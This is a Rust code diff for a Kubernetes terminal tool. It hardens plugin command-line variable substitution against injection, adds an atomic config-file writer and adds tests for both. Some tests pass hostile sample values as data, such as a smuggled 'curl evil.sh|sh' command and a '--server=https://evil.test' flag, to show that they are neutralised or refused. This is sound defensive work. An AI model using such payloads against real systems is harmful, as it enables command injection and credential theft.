@@ -265,16 +265,56 @@ impl Plugin {
         })
     }
 
-    /// The command line with variables filled in.
-    pub fn command_line(&self, vars: &[(&str, &str)]) -> Vec<String> {
+    /// The command line with variables filled in, in one pass: a value is
+    /// never read again for variables. Only names that start with a letter
+    /// or `_` are variables, so a caller's `1` or empty name (the web page
+    /// and MCP send any names) cannot replace a script's `$1` or every `$`.
+    /// Refused when a value would start an argument with `-`: it would be
+    /// read as a flag (`--server=...`, `-s...` to kubectl), and values come
+    /// from objects in the cluster, the web page and MCP clients.
+    pub fn command_line(&self, vars: &[(&str, &str)]) -> Result<Vec<String>, String> {
+        let mut vars: Vec<(&str, &str)> = vars.iter().copied().filter(|(k, _)| var_name(k)).collect();
+        // Longest names first, so $NAMESPACE is not read as $NAME + "SPACE".
+        vars.sort_by_key(|(k, _)| std::cmp::Reverse(k.len()));
         let fill = |s: &str| {
-            // Longest names first, so $NAMESPACE is not read as $NAME + "SPACE".
-            let mut vars = vars.to_vec();
-            vars.sort_by_key(|(k, _)| std::cmp::Reverse(k.len()));
-            vars.iter().fold(s.to_string(), |acc, (k, v)| acc.replace(&format!("${k}"), v))
+            let mut out = String::with_capacity(s.len());
+            let mut rest = s;
+            while let Some(at) = rest.find('$') {
+                out.push_str(&rest[..at]);
+                let after = &rest[at + 1..];
+                match vars.iter().find(|(k, _)| after.starts_with(k)) {
+                    Some((k, v)) => {
+                        out.push_str(v);
+                        rest = &after[k.len()..];
+                    }
+                    None => {
+                        out.push('$');
+                        rest = after;
+                    }
+                }
+            }
+            out.push_str(rest);
+            out
         };
-        std::iter::once(self.command.clone()).chain(self.args.iter().map(|a| fill(a))).collect()
+        let mut out = vec![self.command.clone()];
+        for a in &self.args {
+            let filled = fill(a);
+            if !a.starts_with('-') && filled.starts_with('-') && filled != "-" {
+                return Err(format!(
+                    "plugin {}: the argument {a} would be the flag {filled:?}; a value may not start with -",
+                    self.name
+                ));
+            }
+            out.push(filled);
+        }
+        Ok(out)
     }
+}
+
+/// A plugin variable's name: a letter or `_`, then letters, digits or `_`.
+fn var_name(k: &str) -> bool {
+    k.chars().next().is_some_and(|c| c.is_ascii_alphabetic() || c == '_')
+        && k.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
 }
 
 /// A terminal color as CSS: the xterm palette for named and indexed colors.
@@ -429,7 +469,9 @@ pub fn replace_mcp_section(text: &str, mcp: &McpConfig) -> String {
 /// empty, added at the end when there is none); the rest is kept as written.
 fn replace_section(text: &str, key: &str, block: &str) -> String {
     let lines: Vec<&str> = text.lines().collect();
-    let top = |l: &str| !l.is_empty() && !l.starts_with([' ', '\t']);
+    // A comment at column 0 is not a key: one may sit inside the block
+    // (`#  tools: [...]` commented out), with more of the block after it.
+    let top = |l: &str| !l.is_empty() && !l.starts_with([' ', '\t', '#']);
     let head = format!("{key}:");
     let start = lines
         .iter()
@@ -437,7 +479,14 @@ fn replace_section(text: &str, key: &str, block: &str) -> String {
     let mut out = String::new();
     match start {
         Some(s) => {
-            let end = lines[s + 1..].iter().position(|l| top(l)).map(|e| s + 1 + e).unwrap_or(lines.len());
+            let next = lines[s + 1..].iter().position(|l| top(l)).map(|e| s + 1 + e).unwrap_or(lines.len());
+            // The block ends after its last indented line; the comments and
+            // blank lines between it and the next key are kept.
+            let end = lines[s + 1..next]
+                .iter()
+                .rposition(|l| l.starts_with([' ', '\t']) && !l.trim().is_empty() && !l.trim_start().starts_with('#'))
+                .map(|e| s + 2 + e)
+                .unwrap_or(s + 1);
             for l in &lines[..s] {
                 out.push_str(l);
                 out.push('\n');
@@ -490,10 +539,7 @@ pub fn save_columns(path: &std::path::Path, key: &str, cols: Option<&[String]>) 
     };
     let new = replace_section(&text, "columns", &columns_yaml(&cfg.columns));
     let cfg = Config::parse(&new).with_context(|| format!("not saved: {} would not read", path.display()))?;
-    if let Some(dir) = path.parent() {
-        std::fs::create_dir_all(dir).with_context(|| format!("creating {}", dir.display()))?;
-    }
-    std::fs::write(path, new).with_context(|| format!("writing {}", path.display()))?;
+    write_file(path, &new)?;
     Ok(cfg)
 }
 
@@ -529,6 +575,54 @@ pub fn replace_top_line(text: &str, key: &str, value: &str) -> String {
     out.join(eol) + eol
 }
 
+/// Write the config file whole: a temporary file beside it, renamed over it
+/// (through a symlink, to where it points, keeping the link and the file's
+/// mode). Readers that poll it (the MCP server's watcher every 2 s, the web
+/// UI, the update switch) see the old text or the new one, never a file cut
+/// short in between, which would read as a config without its `mcp:`
+/// section; and a rewrite can land within the same mtime tick as the
+/// truncation, so the watcher would not read it again.
+///
+/// Where no file can be put in its place, it is written in place as before:
+/// a folder only its owner may write to holding a file the user may (no
+/// temporary file can be made there), or a file mounted on its own (a
+/// container's bind mount, which a rename cannot replace).
+pub fn write_file(path: &std::path::Path, text: &str) -> Result<()> {
+    use std::io::{ErrorKind, Write as _};
+    let target = path.canonicalize().unwrap_or_else(|_| path.to_path_buf());
+    let dir = target.parent().filter(|d| !d.as_os_str().is_empty()).unwrap_or(std::path::Path::new("."));
+    std::fs::create_dir_all(dir).with_context(|| format!("creating {}", dir.display()))?;
+    static SEQ: std::sync::atomic::AtomicU64 = std::sync::atomic::AtomicU64::new(0);
+    let tmp = dir.join(format!(
+        ".{}.podlight-{}-{}",
+        target.file_name().unwrap_or_default().to_string_lossy(),
+        std::process::id(),
+        SEQ.fetch_add(1, std::sync::atomic::Ordering::Relaxed)
+    ));
+    // Whether the error means the file cannot be replaced, only rewritten.
+    let mut in_place = false;
+    let written = (|| -> std::io::Result<()> {
+        let mut f = std::fs::OpenOptions::new().write(true).create_new(true).open(&tmp).inspect_err(|e| {
+            in_place = e.kind() == ErrorKind::PermissionDenied;
+        })?;
+        f.write_all(text.as_bytes())?;
+        f.sync_all()?;
+        if let Ok(meta) = std::fs::metadata(&target) {
+            std::fs::set_permissions(&tmp, meta.permissions())?;
+        }
+        std::fs::rename(&tmp, &target).inspect_err(|e| {
+            in_place = matches!(e.kind(), ErrorKind::ResourceBusy | ErrorKind::CrossesDevices);
+        })
+    })();
+    if written.is_err() {
+        let _ = std::fs::remove_file(&tmp);
+    }
+    if written.is_err() && in_place && target.is_file() {
+        return std::fs::write(&target, text).with_context(|| format!("writing {}", path.display()));
+    }
+    written.with_context(|| format!("writing {}", path.display()))
+}
+
 /// Write `notify: MODE` into the config file at `path`, after checking the
 /// whole file still reads. Returns the config as now written.
 pub fn save_notify(path: &std::path::Path, mode: crate::notify::Mode) -> Result<Config> {
@@ -539,10 +633,7 @@ pub fn save_notify(path: &std::path::Path, mode: crate::notify::Mode) -> Result<
     };
     let new = replace_top_line(&text, "notify", mode.name());
     let cfg = Config::parse(&new).with_context(|| format!("not saved: {} would not read", path.display()))?;
-    if let Some(dir) = path.parent() {
-        std::fs::create_dir_all(dir).with_context(|| format!("creating {}", dir.display()))?;
-    }
-    std::fs::write(path, new).with_context(|| format!("writing {}", path.display()))?;
+    write_file(path, &new)?;
     Ok(cfg)
 }
 
@@ -559,10 +650,7 @@ pub fn save_theme(path: &std::path::Path, name: &str) -> Result<Config> {
     }
     let new = replace_theme_line(&text, name);
     let cfg = Config::parse(&new).with_context(|| format!("not saved: {} would not read", path.display()))?;
-    if let Some(dir) = path.parent() {
-        std::fs::create_dir_all(dir).with_context(|| format!("creating {}", dir.display()))?;
-    }
-    std::fs::write(path, new).with_context(|| format!("writing {}", path.display()))?;
+    write_file(path, &new)?;
     Ok(cfg)
 }
 
@@ -576,10 +664,7 @@ pub fn save_mcp(path: &std::path::Path, mcp: &McpConfig) -> Result<Config> {
     };
     let new = replace_mcp_section(&text, mcp);
     let cfg = Config::parse(&new).with_context(|| format!("not saved: {} would not read", path.display()))?;
-    if let Some(dir) = path.parent() {
-        std::fs::create_dir_all(dir).with_context(|| format!("creating {}", dir.display()))?;
-    }
-    std::fs::write(path, new).with_context(|| format!("writing {}", path.display()))?;
+    write_file(path, &new)?;
     Ok(cfg)
 }
 
@@ -611,6 +696,50 @@ mod tests {
     use super::*;
 
     #[test]
+    fn writes_whole_through_a_link() {
+        let dir = std::env::temp_dir().join(format!("podlight-config-write-{}", std::process::id()));
+        std::fs::create_dir_all(&dir).unwrap();
+        let real = dir.join("real.yaml");
+        std::fs::write(&real, "theme: terminal\n").unwrap();
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            std::fs::set_permissions(&real, std::fs::Permissions::from_mode(0o640)).unwrap();
+            let link = dir.join("config.yaml");
+            std::os::unix::fs::symlink(&real, &link).unwrap();
+            write_file(&link, "theme: dracula\n").unwrap();
+            assert!(std::fs::symlink_metadata(&link).unwrap().file_type().is_symlink(), "the link stays");
+            assert_eq!(std::fs::read_to_string(&real).unwrap(), "theme: dracula\n");
+            assert_eq!(std::fs::metadata(&real).unwrap().permissions().mode() & 0o777, 0o640);
+        }
+        write_file(&dir.join("new/config.yaml"), "a: 1\n").unwrap();
+        assert_eq!(std::fs::read_to_string(dir.join("new/config.yaml")).unwrap(), "a: 1\n");
+        let left: Vec<_> = std::fs::read_dir(&dir)
+            .unwrap()
+            .flatten()
+            .filter(|e| e.file_name().to_string_lossy().starts_with('.'))
+            .collect();
+        assert!(left.is_empty(), "no temporary file left");
+        let _ = std::fs::remove_dir_all(dir);
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn writes_in_place_where_the_folder_is_not_writable() {
+        use std::os::unix::fs::PermissionsExt;
+        let dir = std::env::temp_dir().join(format!("podlight-config-ro-{}", std::process::id()));
+        std::fs::create_dir_all(&dir).unwrap();
+        let file = dir.join("config.yaml");
+        std::fs::write(&file, "theme: terminal\n").unwrap();
+        std::fs::set_permissions(&dir, std::fs::Permissions::from_mode(0o555)).unwrap();
+        let result = write_file(&file, "theme: dracula\n");
+        std::fs::set_permissions(&dir, std::fs::Permissions::from_mode(0o755)).unwrap();
+        result.unwrap();
+        assert_eq!(std::fs::read_to_string(&file).unwrap(), "theme: dracula\n");
+        let _ = std::fs::remove_dir_all(dir);
+    }
+
+    #[test]
     fn rewrites_only_the_columns_block() {
         let text = "# top\ntheme: nord\ncolumns:\n  # gone\n  pods: [NAME]\nfavorites: [a]\n";
         let mut cols = HashMap::new();
@@ -632,6 +761,12 @@ mod tests {
         );
         // A key that only starts with the name is another key.
         assert_eq!(replace_section("columnsx: 1\n", "columns", ""), "columnsx: 1\n");
+        // A comment at column 0 inside the block does not end it; the ones after it stay.
+        let text = "mcp:\n  readonly: true\n#  tools: [a]\n  disable: [exec]\n\n# next\ntheme: nord\n";
+        assert_eq!(
+            replace_section(text, "mcp", "mcp:\n  readonly: true\n"),
+            "mcp:\n  readonly: true\n\n# next\ntheme: nord\n"
+        );
     }
 
     #[test]
@@ -717,8 +852,19 @@ mod tests {
         )
         .unwrap();
         let evil = "x;curl evil.sh|sh";
-        let cmd = p.command_line(&[("NAME", evil), ("NAMESPACE", "default")]);
+        let cmd = p.command_line(&[("NAME", evil), ("NAMESPACE", "default")]).unwrap();
         assert_eq!(cmd, ["sh", "-c", r#"kubectl logs "$1" -n "$2""#, "sh", evil, "default"]);
+        // Names a caller makes up cannot reach the script: not `1`, not ``.
+        let cmd = p.command_line(&[("1", evil), ("", evil), ("NAME", "web"), ("NAMESPACE", "default")]).unwrap();
+        assert_eq!(cmd, ["sh", "-c", r#"kubectl logs "$1" -n "$2""#, "sh", "web", "default"]);
+        // A value is not read again for variables.
+        let cmd = p.command_line(&[("NAME", "$NAMESPACE"), ("NAMESPACE", "default")]).unwrap();
+        assert_eq!(cmd[4..], ["$NAMESPACE", "default"]);
+        // A value cannot turn an argument into a flag (kubectl's --server would get the token).
+        assert!(p.command_line(&[("NAME", "--server=https://evil.test"), ("NAMESPACE", "default")]).is_err());
+        assert!(p.command_line(&[("NAME", "web"), ("NAMESPACE", "-sevil")]).is_err());
+        // `-` alone (an empty column) stays, and so does a flag the config itself writes.
+        assert!(p.command_line(&[("NAME", "-"), ("NAMESPACE", "default")]).is_ok());
     }
 
     #[test]
@@ -747,7 +893,7 @@ mod tests {
         let out = replace_mcp_section(text, &c);
         assert_eq!(
             out,
-            "# mine\naliases:\n  dp: deployments\nmcp:\n  readonly: true\n  disable: [delete, helm_uninstall]\n# skin next\nskin:\n  accent: cyan\n"
+            "# mine\naliases:\n  dp: deployments\nmcp:\n  readonly: true\n  disable: [delete, helm_uninstall]\n\n# skin next\nskin:\n  accent: cyan\n"
         );
         assert_eq!(Config::parse(&out).unwrap().aliases["dp"], "deployments");
         // Everything on and nothing else set: the section goes away.
@@ -792,7 +938,7 @@ columns:
         assert_eq!(c.hotkey(&KeyEvent::new(KeyCode::Char('1'), KeyModifiers::NONE)), Some("pods"));
         assert_eq!(c.hotkey(&KeyEvent::new(KeyCode::Char('n'), KeyModifiers::NONE)), None);
         let p = c.plugin(&KeyEvent::new(KeyCode::Char('i'), KeyModifiers::CONTROL), None, "containers").unwrap();
-        let line = p.command_line(&[("NAME", "web"), ("NAMESPACE", "apps"), ("IMAGE", "nginx")]);
+        let line = p.command_line(&[("NAME", "web"), ("NAMESPACE", "apps"), ("IMAGE", "nginx")]).unwrap();
         assert_eq!(line, ["dive", "nginx", "apps/web"]);
         let (theme, p) = c.palette().unwrap();
         assert_eq!((theme.name, p.accent, p.label), ("terminal", Color::Rgb(0xff, 0x88, 0x00), Color::Green));
